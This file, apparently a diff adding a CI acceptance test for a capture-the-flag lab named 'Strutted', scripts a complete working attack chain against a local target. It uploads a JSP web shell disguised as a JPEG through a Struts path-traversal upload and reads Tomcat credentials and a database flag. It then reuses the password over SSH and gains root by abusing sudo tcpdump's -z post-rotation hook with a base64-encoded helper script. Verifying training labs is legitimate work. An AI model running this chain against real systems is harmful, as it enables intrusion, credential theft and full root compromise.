@@ -1,0 +1,155 @@
+#!/usr/bin/env python3
+"""Continuous player-side Strutted Web -> SSH User -> tcpdump Root acceptance."""
+from __future__ import annotations
+
+import base64
+import json
+import os
+from pathlib import Path
+import re
+import subprocess
+import time
+from urllib.request import Request, urlopen
+from urllib.error import HTTPError
+
+BASE = os.environ.get("STRUTTED_BASE_URL", "http://127.0.0.1:18080").rstrip("/")
+SSH_PORT = os.environ.get("STRUTTED_SSH_PORT", "10022")
+ROOT = Path(__file__).resolve().parents[3]
+FLAGS = json.loads((ROOT / "labs/strutted/flags/releases/1.0.0.json").read_text(encoding="utf-8"))["flags"]
+PROBE = "/strutted-full-chain-probe.jsp"
+
+
+def http(path: str, data: bytes | None = None, headers: dict[str, str] | None = None) -> str:
+    request = Request(BASE + path, data=data, headers=headers or {})
+    try:
+        with urlopen(request, timeout=25) as response:
+            body = response.read().decode("utf-8", "replace")
+            if response.status != 200:
+                raise AssertionError(f"HTTP {path}: unexpected status {response.status}")
+            return body
+    except HTTPError as error:
+        raise AssertionError(f"HTTP {path}: {error.code}: {error.read().decode('utf-8','replace')[:300]}") from error
+
+
+def ssh(command: str, password: str) -> str:
+    env = os.environ.copy()
+    env["SSHPASS"] = password
+    result = subprocess.run(
+        [
+            "sshpass", "-e", "ssh",
+            "-p", SSH_PORT,
+            "-o", "BatchMode=no",
+            "-o", "StrictHostKeyChecking=no",
+            "-o", "UserKnownHostsFile=/dev/null",
+            "-o", "LogLevel=ERROR",
+            "-o", "ConnectTimeout=10",
+            "james@127.0.0.1",
+            command,
+        ],
+        env=env,
+        capture_output=True,
+        text=True,
+        timeout=35,
+    )
+    if result.returncode != 0:
+        raise AssertionError("SSH command failed: " + result.stderr[-500:])
+    return result.stdout.strip()
+
+
+def upload_probe() -> None:
+    jsp = (
+        '<%@ page contentType="text/plain" %>'
+        '<%@ page import="java.nio.file.*" %>'
+        '<%@ page import="java.sql.*" %>'
+        '<% out.print("STRUTTED_USER=" + System.getProperty("user.name") + "\\n");'
+        'out.print(Files.readString(Paths.get("/etc/tomcat9/tomcat-users.xml")));'
+        'try(Connection c=DriverManager.getConnection("jdbc:sqlite:/var/lib/strutted/data/url_mappings.db");'
+        'PreparedStatement p=c.prepareStatement("SELECT CONFIG_VALUE FROM APP_CONFIG WHERE CONFIG_KEY = \'web_flag\'");'
+        'ResultSet r=p.executeQuery()){if(r.next())out.print("\\nWEB_FLAG=" + r.getString(1));} %>'
+    ).encode()
+    boundary = "----TTPStruttedFullChain"
+    body = (
+        f"--{boundary}\r\n"
+        'Content-Disposition: form-data; name="Upload"; filename="probe.jpg"\r\n'
+        "Content-Type: image/jpeg\r\n\r\n"
+    ).encode() + b"\xff\xd8\xff" + jsp + (
+        f"\r\n--{boundary}\r\n"
+        'Content-Disposition: form-data; name="top.UploadFileName"\r\n\r\n'
+        "../../strutted-full-chain-probe.jsp"
+        f"\r\n--{boundary}--\r\n"
+    ).encode()
+    upload = http(
+        "/upload.action",
+        data=body,
+        headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+    )
+    if "Your image is ready" not in upload:
+        raise AssertionError("Native Struts upload did not accept the player-generated probe")
+
+    last = ""
+    for _ in range(20):
+        try:
+            last = http(PROBE)
+            if "STRUTTED_USER=tomcat" in last and FLAGS["web"] in last:
+                break
+        except AssertionError:
+            time.sleep(1)
+    if "STRUTTED_USER=tomcat" not in last:
+        raise AssertionError("Uploaded JSP did not execute as the real tomcat service identity")
+    if FLAGS["web"] not in last:
+        raise AssertionError("Uploaded JSP did not retrieve the exact Web Flag from the real SQLite APP_CONFIG")
+    print("PASS: public HTTP -> genuine Struts upload flaw -> tomcat execution -> exact Web Flag")
+
+    match = re.search(r'<user username="admin" password="([^"]+)"', last)
+    if not match:
+        raise AssertionError("Tomcat configuration exposed through the Web foothold did not contain the documented sample credential")
+    password = match.group(1)
+    if not password:
+        raise AssertionError("Recovered SSH credential is empty")
+    return password
+
+
+def main() -> None:
+    if not Path("/usr/bin/sshpass").exists():
+        raise SystemExit("sshpass is required by the CI player client")
+    password = upload_probe()
+
+    identity_and_user = ssh("id -un && cat /home/james/user.txt", password).splitlines()
+    if identity_and_user != ["james", FLAGS["user"]]:
+        raise AssertionError("Recovered Tomcat configuration credential did not yield james and the exact User Flag")
+    print("PASS: Web foothold -> Tomcat configuration credential reuse -> SSH james -> exact User Flag")
+
+    helper = (
+        "#!/bin/sh\n"
+        "set -eu\n"
+        "printf 'uid=%s\\n' \"$(id -u)\" > /home/james/.ttp-strutted-root-proof\n"
+        "cat /root/root.txt >> /home/james/.ttp-strutted-root-proof\n"
+        "chmod 0644 /home/james/.ttp-strutted-root-proof\n"
+    ).encode()
+    encoded = base64.b64encode(helper).decode("ascii")
+    ssh(
+        "printf '%s' '" + encoded + "' | base64 -d > /home/james/.ttp-strutted-root-helper.sh "
+        "&& chmod 0700 /home/james/.ttp-strutted-root-helper.sh",
+        password,
+    )
+    root_proof = ssh(
+        "set -eu; "
+        "sudo -n /usr/sbin/tcpdump -ln -i lo -w /dev/null -W 1 -G 1 "
+        "-z /home/james/.ttp-strutted-root-helper.sh -Z root >/tmp/ttp-strutted-tcpdump.log 2>&1 & "
+        "capture=$!; sleep 0.2; curl -fsS http://127.0.0.1/ >/dev/null; wait $capture; "
+        "cat /home/james/.ttp-strutted-root-proof",
+        password,
+    ).splitlines()
+    if root_proof != ["uid=0", FLAGS["root"]]:
+        raise AssertionError("Real tcpdump post-rotation helper did not run as root and retrieve the exact Root Flag")
+    ssh("rm -f /home/james/.ttp-strutted-root-helper.sh /home/james/.ttp-strutted-root-proof", password)
+    print("PASS: SSH james -> real sudo tcpdump post-rotation helper -> UID 0 -> exact Root Flag")
+
+    try:
+        http(PROBE)
+    finally:
+        print("STRUTTED_CONTINUOUS_PLAYER_FULL_CHAIN=PASS")
+
+
+if __name__ == "__main__":
+    main()
